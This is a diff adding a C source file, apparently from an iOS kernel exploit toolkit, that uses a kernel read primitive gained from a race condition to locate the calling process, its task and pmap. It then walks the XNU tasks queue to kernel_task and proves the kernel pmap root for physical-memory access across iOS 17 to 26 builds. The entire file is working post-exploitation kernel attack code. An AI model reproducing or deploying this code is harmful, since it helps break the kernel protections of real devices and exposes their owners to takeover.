@@ -1,0 +1,290 @@
+//
+//  ds_chain.c — the verified self-chain + the kernel pmap discovery.
+//
+//  Hop-by-hop invariants (all kernel-enforced, never "looks plausible"):
+//   * thread_ro.tr_proc: the proc's pid must equal getpid().
+//   * proc_ro.pr_proc must back-reference self_proc (kernel panics when these
+//     disagree — it is the kernel's own invariant).
+//   * task.map = 0x28 and task.tasks = 0x30 are READ FROM SOURCE (xnu-8796.141.3
+//     osfmk/kern/task.h: struct task { lck_mtx_t lock @0x0; os_refcnt_t ref_count
+//     @0x10; 4×bool @0x14; vtimers+loadTag @0x18; task_uniqueid @0x20; map @0x28;
+//     tasks @0x30 }) — release build, no DEVELOPMENT fields.
+//   * map.pmap (0x40, round-43 derivation from vm_map headers; 0x38 alternative) is
+//     accepted only when the pmap's (tte, ttep) root pair is self-consistent.
+//   * The KERNEL pmap is found through the tasks queue: kernel_task is the FIRST task
+//     ever created (task.c:1005-1010) and queue_enter inserts at the tail with the
+//     LAST task's .next pointing back at the `tasks` sentinel in the kernel image
+//     (queue.h:752-767). The sentinel's .next is therefore kernel_task. Round 49
+//     documented this walk exactly; its sentinel check (head.prev == the task we came
+//     from) is implemented verbatim.
+//   * The kernel pmap candidate is ACCEPTED only when it translates a kernel address
+//     (proc_ro, then kernel_base) with a full alias proof. A wrong root cannot pass —
+//     user pmap roots are zeroed over the kernel region (the round-49 finding).
+//
+
+#include "ds_chain.h"
+#include "ds_krw.h"
+#include "ds_race.h"
+#include "ds_physmap.h"
+
+#include <string.h>
+#include <unistd.h>
+
+static uint64_t ds_read_or_zero(uint64_t address) {
+    uint64_t v = 0;
+    if (ds_kread64(address, &v) != 0) { return 0; }
+    return v;
+}
+
+static const uint64_t *ds_t_ro_candidates_for(const ds_branch *branch, size_t *count) {
+    const char *name = branch->name;
+    if (strcmp(name, "17.1-17.3") == 0) { *count = ds_t_ro_candidates_17_1_count; return ds_t_ro_candidates_17_1; }
+    if (strcmp(name, "17.4+") == 0)     { *count = ds_t_ro_candidates_17_4_count; return ds_t_ro_candidates_17_4; }
+    if (strcmp(name, "18.x") == 0)      { *count = ds_t_ro_candidates_18_count;   return ds_t_ro_candidates_18; }
+    if (strcmp(name, "26.x") == 0)      { *count = ds_t_ro_candidates_26_count;   return ds_t_ro_candidates_26; }
+    *count = ds_t_ro_candidates_legacy_count;
+    return ds_t_ro_candidates_legacy;
+}
+
+// ── self_proc: socket → so_background_thread → thread.t_ro → thread_ro.proc ──
+
+static uint64_t ds_find_self_proc(const ds_branch *branch) {
+    const uint64_t control_pcb = ds_race_control_socket_pcb();
+    uint64_t control_addr = ds_read_or_zero(control_pcb + branch->engine.inpcb_inp_socket);
+    if (!ds_kaddr_plausible(control_addr)) {
+        DS_LOG_ERR("chain: inpcb.inp_socket = %#llx not a kernel pointer", (unsigned long long)control_addr);
+        return 0;
+    }
+
+    uint64_t self_thread = ds_read_or_zero(control_addr + branch->engine.socket_so_background);
+    if (!ds_kaddr_plausible(self_thread)) {
+        DS_LOG_ERR("chain: socket.so_background_thread = %#llx not a kernel pointer", (unsigned long long)self_thread);
+        return 0;
+    }
+
+    size_t cand_count = 0;
+    const uint64_t *cands = ds_t_ro_candidates_for(branch, &cand_count);
+    for (size_t i = 0; i < cand_count; i++) {
+        if (ds_krw_faulted) { return 0; }
+        uint64_t t_ro = ds_read_or_zero(self_thread + cands[i]);
+        if (!ds_kaddr_plausible(t_ro)) { continue; }
+
+        uint64_t proc = ds_read_or_zero(t_ro + branch->engine.thread_ro_proc);
+        if (!ds_kaddr_plausible(proc)) { continue; }
+
+        // INVARIANT: the proc's pid must be ours (a wrong offset simply will not match).
+        bool pid_ok = false;
+        for (size_t p = 0; p < ds_proc_pid_count; p++) {
+            uint64_t word = ds_read_or_zero(proc + (ds_proc_pid_candidates[p] & ~7ULL));
+            if (word == 0) { continue; }
+            const uint32_t pid = ds_word_read32(word, proc + ds_proc_pid_candidates[p]);
+            if (pid == (uint32_t)getpid()) {
+                DS_LOG("chain: self_proc %#llx verified (pid match, t_ro %#llx, pid@+0x%llx)",
+                       (unsigned long long)proc, (unsigned long long)cands[i],
+                       (unsigned long long)ds_proc_pid_candidates[p]);
+                ((ds_branch *)branch)->engine.thread_t_ro = cands[i];
+                ((ds_branch *)branch)->structs.proc_p_pid = ds_proc_pid_candidates[p];
+                pid_ok = true;
+                break;
+            }
+        }
+        if (pid_ok) { return proc; }
+        DS_LOG_DEBUG("chain: t_ro candidate %#llx produced no pid match", (unsigned long long)cands[i]);
+    }
+    DS_LOG_ERR("chain: no t_ro candidate verified — self_proc unresolved");
+    return 0;
+}
+
+// ── proc_ro: back-ref invariant ─────────────────────────────────────────
+
+static uint64_t ds_resolve_proc_ro(const ds_branch *branch, uint64_t self_proc) {
+    uint64_t proc_ro = ds_read_or_zero(self_proc + branch->structs.proc_p_proc_ro);
+    if (!ds_kaddr_plausible(proc_ro)) { return 0; }
+    const uint64_t backref = ds_read_or_zero(proc_ro + branch->structs.proc_ro_pr_proc);
+    if (backref != self_proc) {
+        DS_LOG_ERR("chain: proc_ro.pr_proc %#llx does not back-reference self_proc — refusing",
+                   (unsigned long long)backref);
+        return 0;
+    }
+    return proc_ro;
+}
+
+// ── task: proc_ro.pr_task (split) / proc.task 0x18 (pre-split, same slot) ──
+
+static uint64_t ds_resolve_task(const ds_branch *branch, uint64_t self_proc, uint64_t self_proc_ro) {
+    const uint64_t slot = (self_proc_ro != 0) ? self_proc_ro : self_proc;
+    uint64_t task = ds_read_or_zero(slot + branch->structs.proc_ro_pr_task);
+    return ds_kaddr_plausible(task) ? task : 0;
+}
+
+// ── pmap from task: map (0x28, source-pinned) → pmap candidates, bias-consistency ──
+
+static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
+                                uint64_t *out_bias) {
+    for (size_t p = 0; p < ds_map_pmap_count; p++) {
+        if (ds_krw_faulted) { return 0; }
+        uint64_t map = ds_read_or_zero(task + branch->structs.task_map);
+        if (!ds_kaddr_plausible(map)) {
+            DS_LOG_ERR("chain: task.map (0x%llx) did not read a kernel pointer",
+                       (unsigned long long)branch->structs.task_map);
+            return 0;
+        }
+        uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+        if (!ds_kaddr_plausible(pmap)) { continue; }
+
+        // struct pmap starts with tte (VA of the root) then ttep (PA of the same page):
+        // pmap.h:329, pmap.c:2947 (ttep = ml_static_vtop(tte)) — a live translation.
+        uint64_t tte = ds_read_or_zero(pmap + 0x00);
+        uint64_t ttep = ds_read_or_zero(pmap + 0x08);
+        if (!ds_kernel_va(tte) || ttep == 0) { continue; }
+        const uint64_t bias = tte - ttep;
+        if (bias < DS_PAGE_SIZE || tte <= ttep) { continue; }
+        if ((tte & DS_PAGE_MASK) != 0 || (ttep & DS_PAGE_MASK) != 0) { continue; }
+
+        DS_LOG("chain: pmap %#llx verified (pmap@+0x%llx, root %#llx, bias %#llx)",
+               (unsigned long long)pmap, (unsigned long long)ds_map_pmap_candidates[p],
+               (unsigned long long)tte, (unsigned long long)bias);
+        ((ds_branch *)branch)->structs.map_pmap = ds_map_pmap_candidates[p];
+        *out_bias = bias;
+        return pmap;
+    }
+    DS_LOG_ERR("chain: no map.pmap candidate produced a consistent root pair");
+    return 0;
+}
+
+// ── kernel pmap via the tasks queue (round-49 algorithm, verbatim) ──────
+
+#define DS_TASKS_OFFSET      0x30   // task.h:187 (source-verified)
+#define DS_TASKS_MAX_WALK    512
+
+typedef struct ds_pmap_candidate {
+    uint64_t pmap;
+    uint64_t root_va;
+    uint64_t bias;
+} ds_pmap_candidate;
+
+/// Test a pmap candidate: choose the geometry (zero-read invariants), then require a
+/// FULL alias proof of `probe_va` (a kernel address). Only a true kernel pmap passes.
+static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
+                                ds_pmap_candidate *out) {
+    uint64_t root_va = ds_read_or_zero(pmap + 0x00);
+    if (!ds_kernel_va(root_va)) { return false; }
+
+    const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
+    const ds_geometry *geometry = ds_physmap_select_geometry(candidates, 2, root_va);
+    if (!geometry) { return false; }
+
+    ds_physmap pm = { .root_va = root_va, .bias = bias, .geometry = geometry, .proven = false };
+    uint64_t alias = 0, word = 0;
+    if (!ds_physmap_proven_word(&pm, probe_va, ds_kread64, &alias, &word)) { return false; }
+
+    out->pmap = pmap;
+    out->root_va = root_va;
+    out->bias = bias;
+    DS_LOG("chain: KERNEL pmap accepted (%s): root %#llx translates %#llx → alias %#llx",
+           geometry->name, (unsigned long long)root_va,
+           (unsigned long long)probe_va, (unsigned long long)alias);
+    return true;
+}
+
+static bool ds_find_kernel_pmap(const ds_branch *branch, uint64_t self_task,
+                                uint64_t kernel_base, uint64_t probe_va,
+                                ds_pmap_candidate *out) {
+    // kernel_task's pmap is the kernel pmap. Walk the tasks queue to the sentinel,
+    // then take head.next (= kernel_task, the first task ever created).
+    //
+    // Sentinel detection (round 49, verbatim semantics): the `tasks` queue head is a
+    // standalone queue_head_t in the KERNEL IMAGE — near kernel_base, NOT inside the
+    // zone map where live tasks live. A next that lands in the kernel-image range is
+    // a sentinel CANDIDATE; it is accepted only when head.prev points back at the
+    // task we came from (queue.h:767 — (head)->prev = elt on the last insert).
+    const uint64_t image_floor = kernel_base & ~0xFFFULL;
+    const uint64_t image_ceil = image_floor + 0x2000000ULL;   // 32 MiB of kernel image
+    uint64_t cur = self_task;
+    for (uint32_t step = 0; step < DS_TASKS_MAX_WALK; step++) {
+        if (ds_krw_faulted) { return false; }
+        uint64_t next = ds_read_or_zero(cur + DS_TASKS_OFFSET);
+        if (!ds_kaddr_plausible(next)) {
+            DS_LOG_DEBUG("chain: tasks walk hit a non-kernel value at step %u", step);
+            return false;
+        }
+
+        if (next >= image_floor && next < image_ceil) {
+            const uint64_t head_prev = ds_read_or_zero(next + 8);
+            if (head_prev == cur) {
+                const uint64_t first_task = ds_read_or_zero(next);
+                DS_LOG("chain: %#llx is the tasks QUEUE HEAD — first task %#llx (kernel_task)",
+                       (unsigned long long)next, (unsigned long long)first_task);
+                if (!ds_kaddr_plausible(first_task)) { return false; }
+                cur = first_task;
+                break;
+            }
+            DS_LOG_DEBUG("chain: %#llx in kernel image but prev %#llx ≠ cur — not our sentinel",
+                         (unsigned long long)next, (unsigned long long)head_prev);
+            return false;
+        }
+        cur = next;
+    }
+
+    // cur = kernel_task. task.map (0x28) → kernel_map → pmap candidates.
+    uint64_t map = ds_read_or_zero(cur + branch->structs.task_map);
+    if (!ds_kaddr_plausible(map)) {
+        DS_LOG_ERR("chain: kernel_task.map did not read a kernel pointer");
+        return false;
+    }
+    for (size_t p = 0; p < ds_map_pmap_count; p++) {
+        if (ds_krw_faulted) { return false; }
+        uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+        if (!ds_kaddr_plausible(pmap)) { continue; }
+        uint64_t bias = 0;
+        uint64_t tte = ds_read_or_zero(pmap + 0x00);
+        uint64_t ttep = ds_read_or_zero(pmap + 0x08);
+        if (!ds_kernel_va(tte) || ttep == 0) { continue; }
+        bias = tte - ttep;
+        if (bias < DS_PAGE_SIZE || tte <= ttep) { continue; }
+        if ((tte & DS_PAGE_MASK) != 0 || (ttep & DS_PAGE_MASK) != 0) { continue; }
+        if (ds_test_kernel_pmap(pmap, bias, probe_va, out)) { return true; }
+    }
+    DS_LOG_ERR("chain: kernel pmap candidates did not prove against %#llx", (unsigned long long)probe_va);
+    return false;
+}
+
+int ds_chain_resolve(const ds_branch *branch, uint64_t kernel_base, ds_chain_result *out) {
+    memset(out, 0, sizeof(*out));
+
+    const uint64_t self_proc = ds_find_self_proc(branch);
+    if (!ds_kaddr_plausible(self_proc)) { return DS_RC_CHAIN; }
+    out->self_proc = self_proc;
+
+    const uint64_t proc_ro = ds_resolve_proc_ro(branch, self_proc);
+    if (ds_krw_faulted) { return DS_RC_CHAIN; }
+    out->self_proc_ro = proc_ro;   // 0 = pre-split build (iOS < 15.2), legitimate
+
+    const uint64_t task = ds_resolve_task(branch, self_proc, proc_ro);
+    if (!ds_kaddr_plausible(task)) {
+        DS_LOG_ERR("chain: task unresolved");
+        return DS_RC_CHAIN;
+    }
+    out->self_task = task;
+
+    uint64_t bias = 0;
+    const uint64_t self_pmap = ds_resolve_pmap(branch, task, &bias);
+    if (!ds_kaddr_plausible(self_pmap)) { return DS_RC_CHAIN; }
+    out->self_pmap = self_pmap;
+    out->bias = bias;
+
+    // Kernel pmap: user roots do NOT cover the kernel region (round 49), so the
+    // aperture root must come from kernel_task. Probe with proc_ro when split (or
+    // kernel_base when pre-split — any kernel address works).
+    const uint64_t probe_va = (proc_ro != 0) ? proc_ro : kernel_base;
+    ds_pmap_candidate kernel_pmap = {0};
+    if (!ds_find_kernel_pmap(branch, task, kernel_base, probe_va, &kernel_pmap)) {
+        return DS_RC_PHYSMAP;
+    }
+    out->kernel_pmap = kernel_pmap.pmap;
+    out->kernel_pmap_root = kernel_pmap.root_va;
+    out->bias = kernel_pmap.bias;   // the kernel pmap's own (tte, ttep) pair
+
+    snprintf(out->geometry, sizeof(out->geometry), "%s", branch->name);
+    return DS_RC_OK;
+}
